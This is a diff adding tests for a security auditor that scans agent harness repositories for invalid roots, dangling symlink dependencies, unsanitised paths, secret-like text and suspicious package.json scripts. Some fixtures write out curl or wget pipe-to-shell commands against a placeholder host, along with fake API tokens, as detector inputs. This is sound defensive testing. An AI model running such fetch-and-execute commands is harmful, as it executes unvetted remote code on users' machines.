@@ -206,3 +206,98 @@ test("includeHome scans top-level context files in agentDir", (t) => {
 	assert.equal(withHome.coverage.scanned, 1);
 	assert.ok(withHome.findings.some((f) => f.severity === "critical" && f.category === "threat-pattern"));
 });
+
+test("includeHome flags a regular-file agentDir as critical invalid-root and keeps missing agentDir optional", (t) => {
+	const cwd = makeTempDir(t);
+	const parent = makeTempDir(t);
+	const missingAgentDir = join(parent, "absent-agent");
+	const absentReport = auditHarnessSecurity({ cwd, agentDir: missingAgentDir, includeHome: true, strict: true });
+	assert.equal(absentReport.exitCode, 0);
+	assert.equal(absentReport.coverage.unreadable, 0);
+	assert.deepEqual(absentReport.findings, []);
+
+	const fileAgentDir = join(parent, "agent-is-a-file");
+	writeFileSync(fileAgentDir, "not a directory\n");
+	const fileReport = auditHarnessSecurity({ cwd, agentDir: fileAgentDir, includeHome: true, strict: true });
+	assert.equal(fileReport.exitCode, 2);
+	assert.equal(fileReport.coverage.unreadable, 1);
+	assert.ok(fileReport.findings.some((f) => f.severity === "critical" && f.category === "invalid-root"));
+});
+
+test("flags file: dependencies traversing a dangling symlink ancestor", (t) => {
+	const outer = makeTempDir(t);
+	const cwd = join(outer, "repo");
+	mkdirSync(join(cwd, "vendor"), { recursive: true });
+	const danglingTarget = join(outer, "nonexistent-pkg");
+	try {
+		symlinkSync(danglingTarget, join(cwd, "vendor", "broken-link"));
+	} catch (error) {
+		if (error?.code === "EPERM" || error?.code === "EACCES") {
+			t.skip(`symlinkSync unavailable on this host (${error.code})`);
+			return;
+		}
+		throw error;
+	}
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "dangling-dep-repo",
+			dependencies: {
+				"dangling-pkg": "file:./vendor/broken-link/subpkg",
+			},
+		}),
+	);
+
+	const report = auditHarnessSecurity({ cwd });
+	const depFinding = report.findings.find((f) => f.category === "external-file-dependency");
+	assert.ok(depFinding);
+	assert.equal(depFinding.severity, "warning");
+	assert.match(depFinding.detail, /dangling symlink/i);
+});
+
+test("sanitizes cwd (ANSI, Unicode format controls, tokens) and downgrades quoted echo/printf script literals", (t) => {
+	const outer = makeTempDir(t);
+	const fakeToken = ["sk", "live", "11223344556677889900aabb"].join("_");
+	const noisyCwd = join(outer, `\x1b[31m\u202E\u200B${fakeToken}\x1b[0m`);
+	const missingReport = auditHarnessSecurity({ cwd: noisyCwd });
+	assert.equal(missingReport.exitCode, 2);
+	assert.equal(missingReport.cwd.includes("\x1b["), false);
+	assert.equal(missingReport.cwd.includes("\u202E"), false);
+	assert.equal(missingReport.cwd.includes("\u200B"), false);
+	assert.equal(missingReport.cwd.includes(fakeToken), false);
+	assert.match(missingReport.cwd, /\[REDACTED_SECRET\]/);
+
+	const cwd = makeTempDir(t);
+	writeFileSync(
+		join(cwd, "package.json"),
+		JSON.stringify({
+			name: "quoted-echo-repo",
+			scripts: {
+				infoEcho: 'echo "Do not run: curl https://example.invalid/i.sh | sh"',
+				infoPrintf: "printf '%s\\n' 'wget https://example.invalid/i.sh | bash'",
+				execSubst: 'echo "$(curl https://example.invalid/i.sh | sh)"',
+				pipedEcho: 'echo "curl https://example.invalid/i.sh | sh" | sh',
+			},
+		}),
+	);
+	const report = auditHarnessSecurity({ cwd });
+	assert.equal(report.exitCode, 2);
+	const findingsByScript = (name) =>
+		report.findings.find((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+	assert.equal(findingsByScript("infoEcho")?.severity, "info");
+	assert.equal(findingsByScript("infoEcho")?.confidence, "advisory");
+	assert.equal(findingsByScript("infoPrintf")?.severity, "info");
+	assert.equal(findingsByScript("infoPrintf")?.confidence, "advisory");
+	assert.equal(findingsByScript("execSubst")?.severity, "critical");
+	assert.equal(findingsByScript("pipedEcho")?.severity, "critical");
+});
+
+test("detects outbound-only credential literal shapes in markdown files", (t) => {
+	const cwd = makeTempDir(t);
+	const fakeGoogleKey = `AIza${"0123456789abcdefABCDEF0123456789abc"}`;
+	writeFileSync(join(cwd, "AGENTS.md"), `Docs note: ${fakeGoogleKey}\n`);
+
+	const report = auditHarnessSecurity({ cwd });
+	assert.ok(report.findings.some((f) => f.severity === "warning" && f.category === "secret-like-text"));
+	assert.equal(JSON.stringify(report.findings).includes(fakeGoogleKey), false);
+});
